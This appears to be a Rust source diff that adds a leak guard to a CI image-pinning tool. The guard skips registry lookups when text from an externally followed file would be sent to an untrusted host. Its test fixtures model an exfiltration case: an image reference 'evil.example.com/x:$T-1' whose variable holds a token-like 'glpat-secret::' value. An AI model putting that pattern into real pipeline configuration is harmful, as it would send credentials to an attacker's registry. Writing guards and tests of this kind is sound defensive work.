@@ -8,11 +8,12 @@ use super::{GroupPlan, UseState};
 use crate::origin::{Composed, FileId, Part, Project};
 use crate::plugin::{Plugin, ProjectFiles};
 use crate::policy::Location;
+use crate::report::{ReasonClass, Skip};
 use crate::run::Ctx;
+use crate::share::{TEXT_MAX, clip};
 
 /// D446: the followed file of the first leaf of `c` read from one (a
 /// literal whose site is on an external id), else `None`.
-#[cfg_attr(not(test), allow(dead_code))] // build-up: V1e1a.T23
 pub(super) fn followed(c: &Composed) -> Option<FileId> {
     fn first(parts: &[Part]) -> Option<FileId> {
         parts.iter().find_map(|part| match part {
@@ -28,7 +29,6 @@ pub(super) fn followed(c: &Composed) -> Option<FileId> {
 /// composed bytes of the first `/`-segment intersect a followed leaf and
 /// the segment names the host (ASCII case-insensitive; the segment holds
 /// it, so a port or a form the location normalises counts too).
-#[cfg_attr(not(test), allow(dead_code))] // build-up: V1e1a.T23
 pub(super) fn host_followed(c: &Composed, l: &Location) -> bool {
     let mut spans = Vec::new();
     external_spans(&c.parts, &mut 0, &mut spans);
@@ -55,22 +55,181 @@ fn external_spans(parts: &[Part], off: &mut usize, out: &mut Vec<Range<usize>>) 
     }
 }
 
-/// `groups` with the guarded ones skipped.
+/// Row 61's text (VD47, D449): followed text from `label` would reach
+/// `host` (`host[:port]`, `an unknown host` or `a host named in <label>`).
+fn guard_text(label: &str, host: &str) -> String {
+    format!(
+        "text from {label} would be sent to {host}, which is not a trusted registry \
+         (leak guard; allow with trusted-registries, or send-followed-text to send anyway)"
+    )
+}
+
+/// Step 4b (VG6, D450; §F.7): every group still to be looked up whose
+/// representative holds followed text (the representative is its first
+/// use without any, so then every use holds some, VD47) is looked up only
+/// when its location (the one parse, VD63) is a trusted destination or
+/// `send-followed-text` is on; an untrusted host sent to is recorded for
+/// L5 (D448). Otherwise the group is skipped with row 61 (class `trust`).
+/// A group already skipped keeps its reason.
 pub(super) async fn check<P: Plugin>(
     _p: &P,
-    _ctx: &Ctx,
-    _project: &Project<P::Target>,
-    _states: &[UseState],
+    ctx: &Ctx,
+    project: &Project<P::Target>,
+    states: &[UseState],
     _parsed: &[Option<P::Parsed>],
-    groups: Vec<GroupPlan>,
-    _files: &dyn ProjectFiles,
+    mut groups: Vec<GroupPlan>,
+    files: &dyn ProjectFiles,
 ) -> Vec<GroupPlan> {
+    for g in &mut groups {
+        let Some(rep) = g.rep else { continue };
+        let Ok(c) = &project.uses[rep].value else {
+            continue;
+        };
+        let Some(file) = followed(c) else { continue };
+        let loc = states.get(rep).and_then(|s| s.location.as_ref());
+        let trusted = match loc {
+            Some(l) => ctx.trusted_destination(l).await,
+            None => false,
+        };
+        match loc {
+            Some(_) if trusted => {}
+            Some(l) if ctx.send_followed_text() => ctx.record_followed_sent(&l.host),
+            _ => {
+                let label = files.file(file).map_or("", |f| f.display.as_str());
+                let label = clip(label, TEXT_MAX);
+                let host = match loc {
+                    None => "an unknown host".to_string(),
+                    Some(l) if host_followed(c, l) => format!("a host named in {label}"),
+                    Some(l) => l.port.map_or(l.host.clone(), |p| format!("{}:{p}", l.host)),
+                };
+                g.row = Some(Skip::new(ReasonClass::Trust, guard_text(&label, &host)));
+                g.rep = None;
+            }
+        }
+    }
     groups
+}
+
+/// Followed projects for the tests of the guard, the stale-pin rule and
+/// the printers (D501, D502): a run file and one followed file.
+#[cfg(test)]
+pub(super) mod support {
+    use std::sync::Arc;
+
+    use super::super::fake::{FakeModel, FakeTarget, Model, sel, var};
+    use super::super::{GroupPlan, UseState, decide};
+    use crate::files::{Followed, MemFiles};
+    use crate::follow::External;
+    use crate::origin::{FileId, Part, Project, Site};
+    use crate::plugin::{Plugin, ProjectEnv, ProjectFiles};
+    use crate::policy::{BaseSettings, Policy, RegistryPrefix, Trust};
+    use crate::run::{Ctx, ResolverEnv, UpdatePolicy};
+
+    /// The followed file's label.
+    pub(crate) const LABEL: &str = "teama/ci-lib:vars.yml";
+    /// The marker no output of a group not looked up may hold (§G.1b).
+    pub(crate) const MARKER: &str = "glpat-secret::";
+
+    /// `base` plus one followed file `LABEL` holding `text`, and its id.
+    pub(crate) fn with_followed<'a>(base: &'a MemFiles, text: &str) -> (Followed<'a>, FileId) {
+        let mut f = Followed::new(base);
+        let e = External::Project {
+            host: "gitlab.example.com".into(),
+            project: "teama/ci-lib".into(),
+            git_ref: None,
+            file: "vars.yml".into(),
+        };
+        let id = f.insert(e, LABEL, Ok(Arc::from(text)));
+        (f, id)
+    }
+
+    /// The site of the first `token` in file `id` (quotes stripped from
+    /// the value).
+    pub(crate) fn site_in(files: &dyn ProjectFiles, id: FileId, token: &str) -> Site {
+        let text = files.file(id).expect("a known file").text.as_deref();
+        let text = text.expect("a readable file");
+        let start = text.find(token).expect("the token");
+        let line = text[..start].matches('\n').count();
+        let value = token.trim_matches(['"', '\'']);
+        Site::new(id, text, line, start..start + token.len(), value, true)
+    }
+
+    /// The bytes `start..start + text.len()` of `at`'s value as a literal.
+    pub(crate) fn sub(at: &Site, start: usize, text: &str) -> Part {
+        Part::Literal {
+            at: at.clone(),
+            range: start..start + text.len(),
+            text: text.to_string(),
+        }
+    }
+
+    /// The run file of [`exfil`]: one use reading followed `T`.
+    pub(crate) const EXFIL: &str = "j:\n  image: evil.example.com/x:$T-1\n";
+    /// The followed file of [`exfil`].
+    pub(crate) const VARS: &str =
+        "T: \"glpat-secret::\"\nH: evil.example.com\nIMG: evil.example.com/y:2\n";
+
+    /// S28's shape: `image: evil.example.com/x:$T-1` in `ci.yml`, `T`
+    /// defined in the followed file `ext`.
+    pub(crate) fn exfil(files: &dyn ProjectFiles, ext: FileId) -> Project<FakeTarget> {
+        let mut m = Model::over(files);
+        let at = m.site("ci.yml", "evil.example.com/x:$T-1");
+        let def_at = site_in(files, ext, "\"glpat-secret::\"");
+        let t_lit = m.lit(&def_at);
+        let t = m.def("T", def_at, "global");
+        let parts = vec![
+            sub(&at, 0, "evil.example.com/x:"),
+            var(t, vec![t_lit]),
+            sub(&at, 21, "-1"),
+        ];
+        m.use_ok("image", at, "j", parts);
+        m.build()
+    }
+
+    /// A context whose policy trusts `trusted` registries, owns `own`
+    /// ones and has `send-followed-text` = `send`.
+    pub(crate) fn ctx(trusted: &[&str], own: &[&str], send: bool) -> Ctx {
+        let entries = |e: &[&str]| -> Vec<RegistryPrefix> {
+            let parse = |s: &&str| RegistryPrefix::parse_entry(s).expect("an entry");
+            e.iter().map(parse).collect()
+        };
+        let trust = Trust {
+            registries: entries(trusted),
+            own_extra: entries(own),
+            ..Trust::default()
+        };
+        let base = BaseSettings {
+            style: crate::policy::Style::Digest,
+            update: UpdatePolicy::for_tests(),
+        };
+        let policy = Policy::new(base, vec![], Arc::new(trust)).with_send_followed_text(send);
+        Ctx::new(UpdatePolicy::for_tests(), 0, ResolverEnv::default()).with_policy(policy)
+    }
+
+    /// Steps 3–4b over `fake`'s model: the model, the states (as `edit`
+    /// leaves them after step 3) and the guarded groups.
+    pub(crate) async fn guarded(
+        fake: &FakeModel,
+        ctx: &Ctx,
+        files: &dyn ProjectFiles,
+        edit: impl FnOnce(&mut Vec<UseState>),
+    ) -> (Project<FakeTarget>, Vec<UseState>, Vec<GroupPlan>) {
+        let (env, sel) = (ProjectEnv::default(), sel());
+        let project = fake.project(files, &env, &sel).expect("a model");
+        let (mut states, parsed) = decide::uses(fake, ctx, &project, &env, &sel, files).await;
+        edit(&mut states);
+        let groups = decide::check(&project, &states, files);
+        let groups = super::check(fake, ctx, &project, &states, &parsed, groups, files).await;
+        (project, states, groups)
+    }
 }
 
 #[cfg(test)]
 mod tests {
+    use super::super::fake::FakeModel;
+    use super::support::*;
     use super::*;
+    use crate::files::MemFiles;
     use crate::origin::{DefId, Part, Site};
     use crate::policy::LocationKind;
 
@@ -172,5 +331,159 @@ mod tests {
         // No followed text at all.
         let run = composed(vec![lit(0, "evil.example.com/x:1")]);
         assert!(!host_followed(&run, &evil));
+    }
+
+    /// Row 61's text for `label` and `host`.
+    fn row61(host: &str) -> Skip {
+        let text = format!(
+            "text from {LABEL} would be sent to {host}, which is not a trusted registry \
+             (leak guard; allow with trusted-registries, or send-followed-text to send anyway)"
+        );
+        Skip::new(ReasonClass::Trust, text)
+    }
+
+    /// S28, row 61 (VG6, D450): a group whose uses all hold followed text
+    /// is skipped for an untrusted host: no representative, class `trust`.
+    #[tokio::test]
+    async fn guard_skips_untrusted() {
+        let base = MemFiles::new().run("ci.yml", EXFIL);
+        let (files, ext) = with_followed(&base, VARS);
+        let fake = FakeModel::new(vec![exfil(&files, ext)]);
+        let ctx = ctx(&[], &[], false);
+        let (_, _, groups) = guarded(&fake, &ctx, &files, |_| {}).await;
+        assert_eq!(
+            (groups[0].row.clone(), groups[0].rep),
+            (Some(row61("evil.example.com")), None)
+        );
+        assert!(ctx.followed_sent().is_empty());
+        assert!(!groups[0].row.as_ref().unwrap().text.contains(MARKER));
+    }
+
+    /// S29, row 62: a trusted destination is looked up; nothing recorded.
+    #[tokio::test]
+    async fn guard_trusted_looks_up() {
+        let base = MemFiles::new().run("ci.yml", EXFIL);
+        let (files, ext) = with_followed(&base, VARS);
+        let fake = FakeModel::new(vec![exfil(&files, ext)]);
+        let ctx = ctx(&["evil.example.com"], &[], false);
+        let (_, _, groups) = guarded(&fake, &ctx, &files, |_| {}).await;
+        assert_eq!((groups[0].row.clone(), groups[0].rep), (None, Some(0)));
+        assert!(ctx.followed_sent().is_empty());
+    }
+
+    /// S30, row 62 (D448): under `send-followed-text` the untrusted host is
+    /// looked up and recorded for L5.
+    #[tokio::test]
+    async fn guard_opt_in_records_host() {
+        let base = MemFiles::new().run("ci.yml", EXFIL);
+        let (files, ext) = with_followed(&base, VARS);
+        let fake = FakeModel::new(vec![exfil(&files, ext)]);
+        let ctx = ctx(&[], &[], true);
+        let (_, _, groups) = guarded(&fake, &ctx, &files, |_| {}).await;
+        assert_eq!((groups[0].row.clone(), groups[0].rep), (None, Some(0)));
+        assert_eq!(ctx.followed_sent(), ["evil.example.com"]);
+    }
+
+    /// Row 61: no location is an unknown host, never sent (also under
+    /// `send-followed-text`).
+    #[tokio::test]
+    async fn guard_unknown_host() {
+        let base = MemFiles::new().run("ci.yml", EXFIL);
+        let (files, ext) = with_followed(&base, VARS);
+        let fake = FakeModel::new(vec![exfil(&files, ext)]);
+        let ctx = ctx(&[], &[], true);
+        let (_, _, groups) = guarded(&fake, &ctx, &files, |s| s[0].location = None).await;
+        assert_eq!(
+            (groups[0].row.clone(), groups[0].rep),
+            (Some(row61("an unknown host")), None)
+        );
+        assert!(ctx.followed_sent().is_empty());
+    }
+
+    /// D449: a host the followed file wrote is not printed.
+    #[tokio::test]
+    async fn guard_host_named_in_label() {
+        let base = MemFiles::new().run("ci.yml", "j:\n  image: $H/x:1\n");
+        let (files, ext) = with_followed(&base, VARS);
+        let mut m = super::super::fake::Model::over(&files);
+        let at = m.site("ci.yml", "$H/x:1");
+        let def_at = site_in(&files, ext, "evil.example.com");
+        let lit = m.lit(&def_at);
+        let h = m.def("H", def_at, "global");
+        let parts = vec![super::super::fake::var(h, vec![lit]), sub(&at, 2, "/x:1")];
+        m.use_ok("image", at, "j", parts);
+        let fake = FakeModel::new(vec![m.build()]);
+        let ctx = ctx(&[], &[], false);
+        let (_, _, groups) = guarded(&fake, &ctx, &files, |_| {}).await;
+        let named = format!("a host named in {LABEL}");
+        assert_eq!(
+            (groups[0].row.clone(), groups[0].rep),
+            (Some(row61(&named)), None)
+        );
+    }
+
+    /// VD47, D450 (review M1): a group with a use without followed text is
+    /// resolved through that use, the first one by (file, line), not the
+    /// first use.
+    #[tokio::test]
+    async fn guard_mixed_group_uses_run_text() {
+        let run = "variables:\n  TAG: \"1\"\na:\n  image: $REG/app:$TAG\nb:\n  image: reg.example.com/app:$TAG\n";
+        let base = MemFiles::new().run("ci.yml", run);
+        let (files, ext) = with_followed(&base, "REG: reg.example.com\n");
+        let mut m = super::super::fake::Model::over(&files);
+        let tag_at = m.site("ci.yml", "\"1\"");
+        let tag_lit = m.lit(&tag_at);
+        let tag = m.def("TAG", tag_at, "global");
+        let reg_at = site_in(&files, ext, "reg.example.com");
+        let reg_lit = m.lit(&reg_at);
+        let reg = m.def("REG", reg_at, "global");
+        let var = super::super::fake::var;
+        let a = m.site("ci.yml", "$REG/app:$TAG");
+        let a_parts = vec![
+            var(reg, vec![reg_lit]),
+            sub(&a, 4, "/app:"),
+            var(tag, vec![tag_lit.clone()]),
+        ];
+        m.use_ok("image", a, "a", a_parts);
+        let b = m.site("ci.yml", "reg.example.com/app:$TAG");
+        let b_parts = vec![sub(&b, 0, "reg.example.com/app:"), var(tag, vec![tag_lit])];
+        m.use_ok("image", b, "b", b_parts);
+        let fake = FakeModel::new(vec![m.build()]);
+        let ctx = ctx(&[], &[], false);
+        let (_, _, groups) = guarded(&fake, &ctx, &files, |_| {}).await;
+        assert_eq!(groups.len(), 1);
+        assert_eq!((groups[0].row.clone(), groups[0].rep), (None, Some(1)));
+        assert!(ctx.followed_sent().is_empty());
+    }
+
+    /// S52, row 71 (PT-C20): `pin.own` makes a destination own, never
+    /// trusted.
+    #[tokio::test]
+    async fn guard_pin_own_not_trusted() {
+        let base = MemFiles::new().run("ci.yml", EXFIL);
+        let (files, ext) = with_followed(&base, VARS);
+        let fake = FakeModel::new(vec![exfil(&files, ext)]);
+        let ctx = ctx(&[], &["evil.example.com"], false);
+        let (_, _, groups) = guarded(&fake, &ctx, &files, |_| {}).await;
+        assert_eq!(
+            (groups[0].row.clone(), groups[0].rep),
+            (Some(row61("evil.example.com")), None)
+        );
+    }
+
+    /// guard (D450, "guard after every other skip"): a group already
+    /// skipped keeps its reason.
+    #[tokio::test]
+    async fn guard_after_other_skips() {
+        let base = MemFiles::new().run("ci.yml", EXFIL);
+        let (files, ext) = with_followed(&base, VARS);
+        let refused = Skip::new(ReasonClass::UnknownValue, "refused");
+        let fake = FakeModel::new(vec![exfil(&files, ext)]).parse_err(0, refused.clone());
+        let ctx = ctx(&[], &[], false);
+        let (_, _, groups) = guarded(&fake, &ctx, &files, |_| {}).await;
+        assert_eq!(
+            (groups[0].row.clone(), groups[0].rep),
+            (Some(refused), None)
+        );
     }
 }
